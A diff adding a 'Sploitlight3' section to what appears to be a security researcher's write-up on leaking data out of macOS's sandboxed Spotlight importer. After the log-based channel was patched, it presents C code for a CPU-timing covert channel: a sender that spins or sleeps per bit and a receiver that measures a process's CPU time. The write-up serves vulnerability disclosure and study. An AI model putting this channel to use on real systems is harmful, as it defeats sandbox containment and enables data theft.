@@ -113,3 +113,86 @@ Sandbox: mdworker(46401) deny(1) network-outbound remote:*1171
 
 This lets us fetch the byte from the log of course.
 
+## Sploitlight3 - the quest for more leaks
+A day after Sploitlight2 was patched, I've decided to test and see what Apple have done - indeed, the logs from `mdworker` simply disappeared!  
+So, I had to come up with a new strategy.  
+One interesting thing you can do is leaking bytes out using CPU spikes. Here's some C code that demonstrates this:
+
+```c
+void leakSingleBit(uint8_t bit)
+{
+    // Grind CPU on high and sleep on low
+    struct timespec ts;
+    int base;
+
+    if (bit)
+    {
+        clock_gettime(CLOCK_MONOTONIC, &ts);
+        base = ts.tv_sec;
+        while (ts.tv_sec - base < 1)
+        {
+            clock_gettime(CLOCK_MONOTONIC, &ts);
+        }
+    }
+    else
+    {
+        sleep(1);
+    }
+}
+
+void leakSingleByte(uint8_t byte)
+{
+    // Leak bit-by-bit
+    for (int i = 0; i < 8; i++)
+    {
+        leakSingleBit(byte & 1);
+        byte >>= 1;
+    }
+}
+```
+
+As you can see - every second I leak a bit by either grinding CPU (representing the value `1`) or sleeping (representing the value `0`).  
+On macOS, measuring CPU time of an arbitrary process is quite straightforward:
+
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <libproc.h>
+#include <inttypes.h>
+#include <time.h>
+
+void measure(pid_t pid)
+{
+    struct proc_taskinfo info = { 0 };
+    int status = 0;
+    uint64_t cpu_time = 0;
+    uint64_t last = 0;
+
+    // Measure forever (or while the target process is alive)
+    for (;;)
+    {
+        // Get info
+        status = proc_pidinfo(pid, PROC_PIDTASKINFO, 0, &info, sizeof(info));
+        if (sizeof(info) != status)
+        {
+            goto cleanup;
+        }
+       
+        // Calculate CPU time
+        cpu_time = info.pti_total_user + info.pti_total_system;
+
+        // Print out and update diff
+        printf("%" PRIu64 "\n", cpu_time - last);
+        last = cpu_time;
+    }
+
+cleanup:
+
+    // Finish
+    return;
+}
+```
+
+When running the leaking program to leak the byte `0xAB`, you'll get a graph for the measurement:
+
